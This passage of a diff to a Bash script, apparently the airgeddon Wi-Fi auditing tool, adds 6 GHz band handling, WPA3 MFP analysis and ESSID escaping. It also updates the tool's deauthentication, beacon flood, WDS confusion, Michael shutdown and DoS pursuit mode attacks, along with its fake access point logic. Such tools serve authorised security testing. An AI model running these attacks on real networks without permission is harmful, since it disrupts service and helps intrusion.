-			language_strings "${language}" 115 "read"
-			return 1
-		fi
+	if ! check_6ghz_thirdparty_tools_compatibility; then
+		return 1
 	fi
 
 	if ! validate_network_encryption_type "WPA"; then
@@ -4185,6 +4836,138 @@ function validate_network_type() {
 	return 0
 }
 
+#Refresh target band id when possible without prompting
+function refresh_target_band_id_if_needed() {
+
+	debug_print
+
+	local mode="${1}"
+
+	if [ "${mode}" = "wps" ]; then
+		if [ -n "${wps_target_band_id}" ] || [[ -z "${wps_channel}" ]] || [[ ! "${wps_channel}" =~ ^[0-9]+$ ]]; then
+			return 0
+		fi
+
+		if [ "${wps_channel}" -le 14 ]; then
+			wps_target_band_id="${band_24ghz}"
+			return 0
+		fi
+
+		wps_target_band_id="${band_5ghz}"
+		return 0
+	fi
+
+	if [ -n "${target_band_id}" ] || [[ -z "${channel}" ]] || [[ ! "${channel}" =~ ^[0-9]+$ ]]; then
+		return 0
+	fi
+
+	local scan_6ghz_allowed=0
+	if [ "${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}" -eq 1 ] && [ -n "${scan_6ghz_enabled}" ] && [ "${scan_6ghz_enabled}" != "0" ]; then
+		scan_6ghz_allowed=1
+	fi
+
+	if [ "${channel}" -le 14 ]; then
+		if [ "${scan_6ghz_allowed}" -eq 1 ] && [[ "${channel}" =~ ^(1|5|9|13)$ ]]; then
+			return 0
+		fi
+		target_band_id="${band_24ghz}"
+		return 0
+	fi
+
+	if [ "${scan_6ghz_allowed}" -eq 1 ] && contains_element "${channel}" "${channels_5ghz_list[@]}" && contains_element "${channel}" "${channels_6ghz_list[@]}"; then
+		return 0
+	fi
+
+	if [ "${scan_6ghz_allowed}" -eq 1 ] && [[ "${channel}" =~ ^${valid_channels_6_ghz_regexp}$ ]]; then
+		target_band_id="${band_6ghz}"
+	else
+		target_band_id="${band_5ghz}"
+	fi
+
+	return 0
+}
+
+#Check target band support for a given interface
+function check_target_band_supported_by_interface() {
+
+	debug_print
+
+	local interface_key="${1}"
+	local band_id="${target_band_id}"
+	if [ "${2}" = "wps" ]; then
+		band_id="${wps_target_band_id}"
+	fi
+
+	if [ -z "${band_id}" ]; then
+		refresh_target_band_id_if_needed "${2}"
+		if [ "${2}" = "wps" ]; then
+			band_id="${wps_target_band_id}"
+		else
+			band_id="${target_band_id}"
+		fi
+	fi
+
+	if [ "${band_id}" = "${band_6ghz}" ] && [ "${interfaces_band_info["${interface_key},6Ghz_allowed"]}" -eq 0 ]; then
+		echo
+		language_strings "${language}" 515 "red"
+		language_strings "${language}" 115 "read"
+		return 1
+	fi
+
+	if [ "${band_id}" = "${band_5ghz}" ] && [ "${interfaces_band_info["${interface_key},5Ghz_allowed"]}" -eq 0 ]; then
+		echo
+		language_strings "${language}" 515 "red"
+		language_strings "${language}" 115 "read"
+		return 1
+	fi
+
+	return 0
+}
+
+#Check 6Ghz support for attacks relying on third-party tools
+function check_6ghz_thirdparty_tools_compatibility() {
+
+	debug_print
+	local target_band_id_to_check
+
+	if [ "${1}" = "secondary" ]; then
+		target_band_id_to_check="${secondary_target_band_id}"
+	else
+		if ! check_target_band_supported_by_interface "main_wifi_interface"; then
+			return 1
+		fi
+		target_band_id_to_check="${target_band_id}"
+	fi
+
+	if [ "${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}" -eq 1 ] && [[ "${target_band_id_to_check}" = "${band_6ghz}" || "${target_band_id_to_check}" = */"${band_6ghz}" ]]; then
+		echo
+		language_strings "${language}" 816 "red"
+		language_strings "${language}" 115 "read"
+		return 1
+	fi
+
+	return 0
+}
+
+#Check 6Ghz compatibility for WPS third-party tools
+function check_6ghz_wps_thirdparty_tools_compatibility() {
+
+	debug_print
+
+	if ! check_target_band_supported_by_interface "main_wifi_interface" "wps"; then
+		return 1
+	fi
+
+	if [ "${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}" -eq 1 ] && [ "${wps_target_band_id}" = "${band_6ghz}" ]; then
+		echo
+		language_strings "${language}" 816 "red"
+		language_strings "${language}" 115 "read"
+		return 1
+	fi
+
+	return 0
+}
+
 #Validate a WPA3 network (any type or only in mixed mode)
 function validate_wpa3_network() {
 
@@ -4218,6 +5001,86 @@ function validate_wpa3_network() {
 			fi
 		fi
 	fi
+
+	return 0
+}
+
+#Analyze MFP status for the selected WPA3 network
+function analyze_wpa3_mfp_status() {
+
+	debug_print
+
+	local mfp_status
+	local mfp_analysis_capture_file
+	local mfp_analysis_cmd
+
+	if ! check_monitor_enabled "${interface}"; then
+		echo
+		language_strings "${language}" 14 "red"
+		language_strings "${language}" 115 "read"
+		return 1
+	fi
+
+	ask_timeout "wpa3_mfp_analysis"
+	echo
+	language_strings "${language}" 844 "yellow"
+	language_strings "${language}" 115 "read"
+
+	rm -rf "${tmpdir}mfp_analysis"* > /dev/null 2>&1
+	recalculate_windows_sizes
+	mfp_analysis_cmd="timeout -s SIGTERM ${timeout_wpa3_mfp_analysis} airodump-ng -c ${channel} -d ${bssid} -w ${tmpdir}mfp_analysis ${interface}"
+	manage_output "+j -bg \"#000000\" -fg \"#FFFFFF\" -geometry ${g1_topright_window} -T \"MFP Analysis\"" "${mfp_analysis_cmd}" "MFP Analysis" "active"
+	if ! wait_for_process "${mfp_analysis_cmd}" "MFP Analysis"; then
+		return 1
+	fi
+
+	mfp_analysis_capture_file="${tmpdir}mfp_analysis-01.cap"
+	mfp_fields=$(tshark -r "${mfp_analysis_capture_file}" -Y "wlan.sa == ${bssid} && wlan.fc.type_subtype == 0x08 && wlan.rsn.capabilities.mfpc" -T fields -e wlan.rsn.capabilities.mfpc -e wlan.rsn.capabilities.mfpr 2> /dev/null | grep -E "True|False|1|0" | head -n 1)
+
+	if [ -n "${mfp_fields}" ]; then
+		mfpc=$(echo "${mfp_fields}" | awk '{print $1}' | cut -d ',' -f1)
+		mfpr=$(echo "${mfp_fields}" | awk '{print $2}' | cut -d ',' -f1)
+
+		[ "${mfpc}" = "True" ] && mfpc=1
+		[ "${mfpc}" = "False" ] && mfpc=0
+		[ "${mfpr}" = "True" ] && mfpr=1
+		[ "${mfpr}" = "False" ] && mfpr=0
+
+		if [ "${mfpc}" -eq 1 ] && [ "${mfpr}" -eq 1 ]; then
+			mfp_status="required"
+		elif [ "${mfpc}" -eq 1 ] && [ "${mfpr}" -eq 0 ]; then
+			mfp_status="capable"
+		elif [ "${mfpc}" -eq 0 ] && [ "${mfpr}" -eq 0 ]; then
+			mfp_status="disabled"
+		else
+			echo
+			language_strings "${language}" 842 "red"
+			language_strings "${language}" 115 "read"
+			return 1
+		fi
+	else
+		echo
+		language_strings "${language}" 842 "red"
+		language_strings "${language}" 115 "read"
+		return 1
+	fi
+
+	echo
+	language_strings "${language}" 841 "blue"
+
+	echo
+	case ${mfp_status} in
+		"disabled")
+			language_strings "${language}" 845 "yellow"
+		;;
+		"required")
+			language_strings "${language}" 846 "yellow"
+		;;
+		"capable")
+			language_strings "${language}" 847 "yellow"
+		;;
+	esac
+	language_strings "${language}" 115 "read"
 
 	return 0
 }
@@ -4419,6 +5282,7 @@ function set_wep_key_script() {
 				echo ""
 				echo -e "BSSID: ${bssid}"
 				echo -e "${wep_texts[${language},2]}: ${channel}"
+				echo -e "${wep_texts[${language},7]}: ${target_band_id}"
 				echo -e "ESSID: ${essid}"
 				echo ""
 				echo "---------------"
@@ -4462,7 +5326,7 @@ function set_wep_key_script() {
 							continue
 						fi
 					fi
-					tmux kill-window -t "${session_name}:\${current_window_name}"
+					tmux kill-window -t "${session_name}:\${current_window_name}" 2> /dev/null
 				done
 			}
 		EOF
@@ -4499,7 +5363,7 @@ function set_wep_key_script() {
 		rm -rf "${tmpdir}${wepdir}${wep_processes_file}"
 		touch "${tmpdir}${wepdir}${wep_processes_file}" > /dev/null 2>&1
 		if [ "\${wep_key_found}" -eq 1 ]; then
-			wep_key_cmd="echo -e '\t${yellow_color}${wep_texts[${language},5]} ${white_color}// ${blue_color}BSSID: ${normal_color}${bssid} ${yellow_color}// ${blue_color}${wep_texts[${language},2]}: ${normal_color}${channel} ${yellow_color}// ${blue_color}ESSID: ${normal_color}${essid}'"
+			wep_key_cmd="echo -e '\t${yellow_color}${wep_texts[${language},5]} ${white_color}// ${blue_color}BSSID: ${normal_color}${bssid} ${yellow_color}// ${blue_color}${wep_texts[${language},2]}: ${normal_color}${channel} ${yellow_color}// ${blue_color}${wep_texts[${language},7]}: ${normal_color}${target_band_id} ${yellow_color}// ${blue_color}ESSID: ${normal_color}${essid}'"
 			wep_key_cmd+="&& echo"
 			wep_key_cmd+="&& echo -e '\t${blue_color}${wep_texts[${language},4]}${normal_color}'"
 			wep_key_cmd+="&& echo"
@@ -5042,6 +5906,11 @@ function launch_dos_pursuit_mode_attack() {
 
 	debug_print
 
+	local escaped_essid
+	local grep_escaped_essid
+	printf -v escaped_essid "%q" "${essid}"
+	grep_escaped_essid=$(printf "%s" "${essid}" | sed 's/[][\\.^$*]/\\&/g')
+
 	rm -rf "${tmpdir}dos_pm"* > /dev/null 2>&1
 	rm -rf "${tmpdir}nws"* > /dev/null 2>&1
 	rm -rf "${tmpdir}clts.csv" > /dev/null 2>&1
@@ -5054,6 +5923,7 @@ function launch_dos_pursuit_mode_attack() {
 		else
 			echo
 			language_strings "${language}" 507 "yellow"
+			launch_fake_ap
 		fi
 	fi
 
@@ -5100,9 +5970,9 @@ function launch_dos_pursuit_mode_attack() {
 			interface_pursuit_mode_scan="${secondary_wifi_interface}"
 			interface_pursuit_mode_deauth="${interface}"
 			iw dev "${interface_pursuit_mode_deauth}" set channel "${channel}" > /dev/null 2>&1
-			manage_output "+j -bg \"#000000\" -fg \"#FF0000\" -geometry ${g1_topleft_window} -T \"${1} (DoS Pursuit mode)\"" "${mdk_command} ${interface_pursuit_mode_deauth} b -n '${essid}' -c ${channel} -s 1000 -h" "${1} (DoS Pursuit mode)"
+			manage_output "+j -bg \"#000000\" -fg \"#FF0000\" -geometry ${g1_topleft_window} -T \"${1} (DoS Pursuit mode)\"" "${mdk_command} ${interface_pursuit_mode_deauth} b -n ${escaped_essid} -c ${channel} -s 1000 -h" "${1} (DoS Pursuit mode)"
 			if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "tmux" ]; then
-				get_tmux_process_id "${mdk_command} ${interface_pursuit_mode_deauth} b -n ${essid} -c ${channel} -s 1000 -h"
+				get_tmux_process_id "${mdk_command} ${interface_pursuit_mode_deauth} b -n ${grep_escaped_essid} -c ${channel} -s 1000 -h"
 				dos_pursuit_mode_attack_pid="${global_process_pid}"
 				global_process_pid=""
 			fi
@@ -5112,9 +5982,9 @@ function launch_dos_pursuit_mode_attack() {
 			interface_pursuit_mode_scan="${secondary_wifi_interface}"
 			interface_pursuit_mode_deauth="${interface}"
 			iw dev "${interface_pursuit_mode_deauth}" set channel "${channel}" > /dev/null 2>&1
-			manage_output "+j -bg \"#000000\" -fg \"#FF0000\" -geometry ${g1_topleft_window} -T \"${1} (DoS Pursuit mode)\"" "${mdk_command} ${interface_pursuit_mode_deauth} w -e '${essid}' -c ${channel}" "${1} (DoS Pursuit mode)"
+			manage_output "+j -bg \"#000000\" -fg \"#FF0000\" -geometry ${g1_topleft_window} -T \"${1} (DoS Pursuit mode)\"" "${mdk_command} ${interface_pursuit_mode_deauth} w -e ${escaped_essid} -c ${channel}" "${1} (DoS Pursuit mode)"
 			if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "tmux" ]; then
-				get_tmux_process_id "${mdk_command} ${interface_pursuit_mode_deauth} w -e ${essid} -c ${channel}"
+				get_tmux_process_id "${mdk_command} ${interface_pursuit_mode_deauth} w -e ${grep_escaped_essid} -c ${channel}"
 				dos_pursuit_mode_attack_pid="${global_process_pid}"
 				global_process_pid=""
 			fi
@@ -5176,39 +6046,31 @@ function launch_dos_pursuit_mode_attack() {
 
 	if [ "${channel}" -gt 14 ]; then
 		if [ "${interface_pursuit_mode_scan}" = "${interface}" ]; then
-			if [ "${interfaces_band_info['main_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
+			if ! check_target_band_supported_by_interface "main_wifi_interface"; then
 				echo
-				language_strings "${language}" 515 "red"
 				kill_dos_pursuit_mode_processes
-				language_strings "${language}" 115 "read"
 				return 1
-			else
-				airodump_band_modifier="abg"
 			fi
 		else
-			if [ "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
+			if ! check_target_band_supported_by_interface "secondary_wifi_interface"; then
 				echo
-				language_strings "${language}" 515 "red"
 				kill_dos_pursuit_mode_processes
-				language_strings "${language}" 115 "read"
 				return 1
-			else
-				airodump_band_modifier="abg"
 			fi
 		fi
-	else
-		if [ "${interface_pursuit_mode_scan}" = "${interface}" ]; then
-			if [ "${interfaces_band_info['main_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
-				airodump_band_modifier="bg"
-			else
-				airodump_band_modifier="abg"
-			fi
+	fi
+
+	if [ "${interface_pursuit_mode_scan}" = "${interface}" ]; then
+		if [ "${interfaces_band_info['main_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
+			airodump_band_modifier="bg"
 		else
-			if [ "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
-				airodump_band_modifier="bg"
-			else
-				airodump_band_modifier="abg"
-			fi
+			airodump_band_modifier="abg"
+		fi
+	else
+		if [ "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
+			airodump_band_modifier="bg"
+		else
+			airodump_band_modifier="abg"
 		fi
 	fi
 
@@ -5217,17 +6079,14 @@ function launch_dos_pursuit_mode_attack() {
 	dos_pursuit_mode_scan_pid=$!
 	dos_pursuit_mode_pids+=("${dos_pursuit_mode_scan_pid}")
 
-	if [[ -n "${2}" ]] && [[ "${2}" = "relaunch" ]]; then
-		if [[ -n "${enterprise_mode}" ]] || [[ -n "${et_mode}" ]]; then
-			launch_fake_ap
-		fi
-	fi
-
 	local processes_file
 	processes_file="${tmpdir}${et_processesfile}"
 	for item in "${dos_pursuit_mode_pids[@]}"; do
 		echo "${item}" >> "${processes_file}"
 	done
+	if [ -n "${dos_pursuit_mode_ap_pid}" ]; then
+		echo "${dos_pursuit_mode_ap_pid}" >> "${processes_file}"
+	fi
 }
 
 #Parse and control pids for DoS pursuit mode attack
@@ -5235,39 +6094,76 @@ pid_control_pursuit_mode() {
 
 	debug_print
 
+	local dos_pursuit_mode_ignored_channel=""
+	local dos_pursuit_mode_relaunched
+	local dos_pm_bssid
+	local dos_pm_current_target_band_id
+
 	rm -rf "${tmpdir}${channelfile}" > /dev/null 2>&1
 	echo "${channel}" > "${tmpdir}${channelfile}"
 
 	while true; do
-		sleep 5
+		sleep 2
 		if grep "${bssid}" "${tmpdir}dos_pm-01.csv" > /dev/null 2>&1; then
 			readarray -t DOS_PM_LINES_TO_PARSE < <(cat < "${tmpdir}dos_pm-01.csv" 2> /dev/null)
+			dos_pursuit_mode_relaunched=0
 
 			for item in "${DOS_PM_LINES_TO_PARSE[@]}"; do
-				if [[ "${item}" =~ ${bssid} ]]; then
-					dos_pm_current_channel=$(echo "${item}" | awk -F "," '{print $4}' | sed 's/^[ ^t]*//')
+				if [[ "${item}" =~ ^Station[[:blank:]]MAC ]]; then
+					break
+				fi
+
+				dos_pm_bssid=$(echo "${item}" | awk -F "," '{print $1}' | sed 's/^[[:blank:]]*//;s/[[:blank:]]*$//')
+				if [ "${dos_pm_bssid}" = "${bssid}" ]; then
+					dos_pm_current_channel=$(echo "${item}" | awk -F "," '{print $4}' | sed 's/^[[:blank:]]*//;s/[[:blank:]]*$//')
 
 					if [[ "${dos_pm_current_channel}" =~ ^([0-9]+)$ ]] && [[ "${BASH_REMATCH[1]}" -ne 0 ]] && [[ "${BASH_REMATCH[1]}" -ne "${channel}" ]]; then
-						channel="${dos_pm_current_channel}"
-						rm -rf "${tmpdir}${channelfile}" > /dev/null 2>&1
-						echo "${channel}" > "${tmpdir}${channelfile}"
-
-						if [ -n "${enterprise_mode}" ]; then
-							sed -ri "s:(channel)=([0-9]{1,3}):\1=${channel}:" "${tmpdir}${hostapd_wpe_file}" 2> /dev/null
-						elif [ -n "${et_mode}" ]; then
-							sed -ri "s:(channel)=([0-9]{1,3}):\1=${channel}:" "${tmpdir}${hostapd_file}" 2> /dev/null
+						if ! set_dos_pursuit_mode_target_band_id "${dos_pm_current_channel}"; then
+							continue
 						fi
 
-						kill_dos_pursuit_mode_processes
+						if [[ "${dos_pm_current_target_band_id}" = "${band_5ghz}" ]] && { [[ "${interfaces_band_info['main_wifi_interface','5Ghz_allowed']}" -eq 0 ]] || [[ "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0 ]]; }; then
+							if [ "${dos_pursuit_mode_ignored_channel}" != "${dos_pm_current_channel}" ]; then
+								echo
+								language_strings "${language}" 813 "yellow"
+								dos_pursuit_mode_ignored_channel="${dos_pm_current_channel}"
+							fi
+							continue
+						fi
+
+						dos_pursuit_mode_ignored_channel=""
+						channel="${dos_pm_current_channel}"
+						target_band_id="${dos_pm_current_target_band_id}"
+						rm -rf "${tmpdir}${channelfile}" > /dev/null 2>&1
+						echo "${channel}" > "${tmpdir}${channelfile}"
+						rm -rf "${tmpdir}${bandfile}" > /dev/null 2>&1
+						echo "${target_band_id}" > "${tmpdir}${bandfile}"
+
+						update_dos_pursuit_mode_hostapd_config
+
+						kill_dos_pursuit_mode_processes "include_ap"
 						launch_dos_pursuit_mode_attack "${1}" "relaunch"
+						dos_pursuit_mode_relaunched=1
+						break
 					fi
 				fi
 			done
+
+			if [ "${dos_pursuit_mode_relaunched}" -eq 1 ]; then
+				continue
+			fi
 		fi
 
-		dos_attack_alive=$(ps uax | awk '{print $2}' | grep -E "^${dos_pursuit_mode_attack_pid}$" 2> /dev/null)
-		if [ -z "${dos_attack_alive}" ]; then
-			break
+		if [[ -n "${enterprise_mode}" ]] || [[ -n "${et_mode}" ]]; then
+			dos_scan_alive=$(ps uax | awk '{print $2}' | grep -E "^${dos_pursuit_mode_scan_pid}$" 2> /dev/null)
+			if [ -z "${dos_scan_alive}" ]; then
+				break
+			fi
+		else
+			dos_attack_alive=$(ps uax | awk '{print $2}' | grep -E "^${dos_pursuit_mode_attack_pid}$" 2> /dev/null)
+			if [ -z "${dos_attack_alive}" ]; then
+				break
+			fi
 		fi
 	done
 
@@ -5340,6 +6236,11 @@ function exec_wdsconfusion() {
 
 	debug_print
 
+	local escaped_essid
+	local grep_escaped_essid
+	printf -v escaped_essid "%q" "${essid}"
+	grep_escaped_essid=$(printf "%s" "${essid}" | sed 's/[][\\.^$*]/\\&/g')
+
 	echo
 	language_strings "${language}" 91 "title"
 	language_strings "${language}" 32 "green"
@@ -5359,8 +6260,8 @@ function exec_wdsconfusion() {
 		language_strings "${language}" 33 "yellow"
 		language_strings "${language}" 4 "read"
 		recalculate_windows_sizes
-		manage_output "+j -bg \"#000000\" -fg \"#FF0000\" -geometry ${g1_topleft_window} -T \"wids / wips / wds confusion attack\"" "${mdk_command} ${interface} w -e '${essid}' -c ${channel}" "wids / wips / wds confusion attack" "active"
-		wait_for_process "${mdk_command} ${interface} w -e ${essid} -c ${channel}" "wids / wips / wds confusion attack"
+		manage_output "+j -bg \"#000000\" -fg \"#FF0000\" -geometry ${g1_topleft_window} -T \"wids / wips / wds confusion attack\"" "${mdk_command} ${interface} w -e ${escaped_essid} -c ${channel}" "wids / wips / wds confusion attack" "active"
+		wait_for_process "${mdk_command} ${interface} w -e ${grep_escaped_essid} -c ${channel}" "wids / wips / wds confusion attack"
 	fi
 }
 
@@ -5368,6 +6269,11 @@ function exec_wdsconfusion() {
 function exec_beaconflood() {
 
 	debug_print
+
+	local escaped_essid
+	local grep_escaped_essid
+	printf -v escaped_essid "%q" "${essid}"
+	grep_escaped_essid=$(printf "%s" "${essid}" | sed 's/[][\\.^$*]/\\&/g')
 
 	echo
 	language_strings "${language}" 92 "title"
@@ -5388,8 +6294,8 @@ function exec_beaconflood() {
 		language_strings "${language}" 33 "yellow"
 		language_strings "${language}" 4 "read"
 		recalculate_windows_sizes
-		manage_output "+j -bg \"#000000\" -fg \"#FF0000\" -geometry ${g1_topleft_window} -T \"beacon flood attack\"" "${mdk_command} ${interface} b -n '${essid}' -c ${channel} -s 1000 -h" "beacon flood attack" "active"
-		wait_for_process "${mdk_command} ${interface} b -n ${essid} -c ${channel} -s 1000 -h" "beacon flood attack"
+		manage_output "+j -bg \"#000000\" -fg \"#FF0000\" -geometry ${g1_topleft_window} -T \"beacon flood attack\"" "${mdk_command} ${interface} b -n ${escaped_essid} -c ${channel} -s 1000 -h" "beacon flood attack" "active"
+		wait_for_process "${mdk_command} ${interface} b -n ${grep_escaped_essid} -c ${channel} -s 1000 -h" "beacon flood attack"
 	fi
 }
 
@@ -5478,13 +6384,21 @@ function mdk_deauth_option() {
 		return
 	fi
 
+	if ! check_target_band_supported_by_interface "main_wifi_interface"; then
+		return
+	fi
+
+	if ! check_6ghz_thirdparty_tools_compatibility; then
+		return
+	fi
+
 	ask_yesno 505 "no"
 	if [ "${yesno}" = "y" ]; then
 		dos_pursuit_mode=1
 
 		if select_secondary_interface "dos_pursuit_mode"; then
 
-			if [[ "${dos_pursuit_mode}" -eq 1 ]] && [[ -n "${channel}" ]] && [[ "${channel}" -gt 14 ]] && [[ "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0 ]]; then
+			if [[ "${dos_pursuit_mode}" -eq 1 && ( ("${target_band_id}" = "${band_6ghz}" && "${interfaces_band_info['secondary_wifi_interface','6Ghz_allowed']}" -eq 0) || ("${target_band_id}" = "${band_5ghz}" && "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0) ) ]]; then
 				echo
 				language_strings "${language}" 394 "red"
 				language_strings "${language}" 115 "read"
@@ -5581,13 +6495,21 @@ function aireplay_deauth_option() {
 		return
 	fi
 
+	if ! check_target_band_supported_by_interface "main_wifi_interface"; then
+		return
+	fi
+
+	if ! check_6ghz_thirdparty_tools_compatibility; then
+		return
+	fi
+
 	ask_yesno 505 "no"
 	if [ "${yesno}" = "y" ]; then
 		dos_pursuit_mode=1
 
 		if select_secondary_interface "dos_pursuit_mode"; then
 
-			if [[ "${dos_pursuit_mode}" -eq 1 ]] && [[ -n "${channel}" ]] && [[ "${channel}" -gt 14 ]] && [[ "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0 ]]; then
+			if [[ "${dos_pursuit_mode}" -eq 1 && ( ("${target_band_id}" = "${band_6ghz}" && "${interfaces_band_info['secondary_wifi_interface','6Ghz_allowed']}" -eq 0) || ("${target_band_id}" = "${band_5ghz}" && "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0) ) ]]; then
 				echo
 				language_strings "${language}" 394 "red"
 				language_strings "${language}" 115 "read"
@@ -5649,6 +6571,14 @@ function wds_confusion_option() {
 		return
 	fi
 
+	if ! check_target_band_supported_by_interface "main_wifi_interface"; then
+		return
+	fi
+
+	if ! check_6ghz_thirdparty_tools_compatibility; then
+		return
+	fi
+
 	ask_yesno 505 "no"
 	if [ "${yesno}" = "y" ]; then
 		dos_pursuit_mode=1
@@ -5658,7 +6588,7 @@ function wds_confusion_option() {
 
 		if select_secondary_interface "dos_pursuit_mode"; then
 
-			if [[ "${dos_pursuit_mode}" -eq 1 ]] && [[ -n "${channel}" ]] && [[ "${channel}" -gt 14 ]] && [[ "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0 ]]; then
+			if [[ "${dos_pursuit_mode}" -eq 1 && ( ("${target_band_id}" = "${band_6ghz}" && "${interfaces_band_info['secondary_wifi_interface','6Ghz_allowed']}" -eq 0) || ("${target_band_id}" = "${band_5ghz}" && "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0) ) ]]; then
 				echo
 				language_strings "${language}" 394 "red"
 				language_strings "${language}" 115 "read"
@@ -5720,13 +6650,21 @@ function beacon_flood_option() {
 		return
 	fi
 
+	if ! check_target_band_supported_by_interface "main_wifi_interface"; then
+		return
+	fi
+
+	if ! check_6ghz_thirdparty_tools_compatibility; then
+		return
+	fi
+
 	ask_yesno 505 "no"
 	if [ "${yesno}" = "y" ]; then
 		dos_pursuit_mode=1
 
 		if select_secondary_interface "dos_pursuit_mode"; then
 
-			if [[ "${dos_pursuit_mode}" -eq 1 ]] && [[ -n "${channel}" ]] && [[ "${channel}" -gt 14 ]] && [[ "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0 ]]; then
+			if [[ "${dos_pursuit_mode}" -eq 1 && ( ("${target_band_id}" = "${band_6ghz}" && "${interfaces_band_info['secondary_wifi_interface','6Ghz_allowed']}" -eq 0) || ("${target_band_id}" = "${band_5ghz}" && "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0) ) ]]; then
 				echo
 				language_strings "${language}" 394 "red"
 				language_strings "${language}" 115 "read"
@@ -5784,6 +6722,10 @@ function auth_dos_option() {
 		return
 	fi
 
+	if ! check_6ghz_thirdparty_tools_compatibility; then
+		return
+	fi
+
 	ask_yesno 505 "no"
 	if [ "${yesno}" = "y" ]; then
 		dos_pursuit_mode=1
@@ -5793,7 +6735,7 @@ function auth_dos_option() {
 
 		if select_secondary_interface "dos_pursuit_mode"; then
 
-			if [[ "${dos_pursuit_mode}" -eq 1 ]] && [[ -n "${channel}" ]] && [[ "${channel}" -gt 14 ]] && [[ "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0 ]]; then
+			if [[ "${dos_pursuit_mode}" -eq 1 && ( ("${target_band_id}" = "${band_6ghz}" && "${interfaces_band_info['secondary_wifi_interface','6Ghz_allowed']}" -eq 0) || ("${target_band_id}" = "${band_5ghz}" && "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0) ) ]]; then
 				echo
 				language_strings "${language}" 394 "red"
 				language_strings "${language}" 115 "read"
@@ -5851,18 +6793,30 @@ function michael_shutdown_option() {
 		return
 	fi
 
+	if ! check_6ghz_thirdparty_tools_compatibility; then
+		return
+	fi
+
 	ask_yesno 505 "no"
 	if [ "${yesno}" = "y" ]; then
 		dos_pursuit_mode=1
 
 		if select_secondary_interface "dos_pursuit_mode"; then
 
-			if [[ "${dos_pursuit_mode}" -eq 1 ]] && [[ -n "${channel}" ]] && [[ "${channel}" -gt 14 ]] && [[ "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0 ]]; then
-				echo
-				language_strings "${language}" 394 "red"
-				language_strings "${language}" 115 "read"
+			if [[ "${dos_pursuit_mode}" -eq 1 ]]; then
+				if [ "${target_band_id}" = "${band_6ghz}" ] && [ "${interfaces_band_info['secondary_wifi_interface','6Ghz_allowed']}" -eq 0 ]; then
+					echo
+					language_strings "${language}" 394 "red"
+					language_strings "${language}" 115 "read"
 
-				return 1
+					return 1
+				elif [ "${target_band_id}" = "${band_5ghz}" ] && [ "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
+					echo
+					language_strings "${language}" 394 "red"
+					language_strings "${language}" 115 "read"
+
+					return 1
+				fi
 			fi
 
 			if ! check_monitor_enabled "${secondary_wifi_interface}"; then
@@ -5921,6 +6875,10 @@ function wep_attack_option() {
 		return 1
 	fi
 
+	if ! check_6ghz_thirdparty_tools_compatibility; then
+		return 1
+	fi
+
 	echo
 	language_strings "${language}" 425 "yellow"
 	language_strings "${language}" 115 "read"
@@ -5957,6 +6915,10 @@ function wps_attacks_parameters() {
 	fi
 
 	if ! ask_channel "wps"; then
+		return 1
+	fi
+
+	if ! check_6ghz_wps_thirdparty_tools_compatibility; then
 		return 1
 	fi
 
@@ -6040,6 +7002,12 @@ function print_options() {
 		language_strings "${language}" 595 "blue"
 	fi
 
+	if "${AIRGEDDON_6GHZ_ENABLED:-true}"; then
+		language_strings "${language}" 819 "blue"
+	else
+		language_strings "${language}" 820 "blue"
+	fi
+
 	reboot_required_text=""
 	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "xterm" ]; then
 		if grep -q "AIRGEDDON_WINDOWS_HANDLING=tmux" "${rc_path}" 2> /dev/null; then
@@ -6078,6 +7046,12 @@ function print_options() {
 		language_strings "${language}" 771 "blue"
 	else
 		language_strings "${language}" 772 "blue"
+	fi
+
+	if "${AIRGEDDON_EVIL_TWIN_SOUNDS:-true}"; then
+		language_strings "${language}" 810 "blue"
+	else
+		language_strings "${language}" 811 "blue"
 	fi
 }
 
@@ -6124,6 +7098,11 @@ function print_all_target_dos_attacks_menu_vars() {
 		language_strings "${language}" 43 "blue"
 		if [ -n "${channel}" ]; then
 			language_strings "${language}" 44 "blue"
+			if [ -n "${target_band_id}" ]; then
+				language_strings "${language}" 832 "blue"
+			else
+				language_strings "${language}" 836 "blue"
+			fi
 		fi
 		if [ -n "${essid}" ]; then
 			if [ "${essid}" = "(Hidden Network)" ]; then
@@ -6138,6 +7117,11 @@ function print_all_target_dos_attacks_menu_vars() {
 	else
 		if [ -n "${channel}" ]; then
 			language_strings "${language}" 44 "blue"
+			if [ -n "${target_band_id}" ]; then
+				language_strings "${language}" 832 "blue"
+			else
+				language_strings "${language}" 836 "blue"
+			fi
 		fi
 		if [ -n "${essid}" ]; then
 			if [ "${essid}" = "(Hidden Network)" ]; then
@@ -6161,6 +7145,11 @@ function print_all_target_vars() {
 		language_strings "${language}" 43 "blue"
 		if [ -n "${channel}" ]; then
 			language_strings "${language}" 44 "blue"
+			if [ -n "${target_band_id}" ]; then
+				language_strings "${language}" 832 "blue"
+			else
+				language_strings "${language}" 836 "blue"
+			fi
 		fi
 		if [ -n "${essid}" ]; then
 			if [ "${essid}" = "(Hidden Network)" ]; then
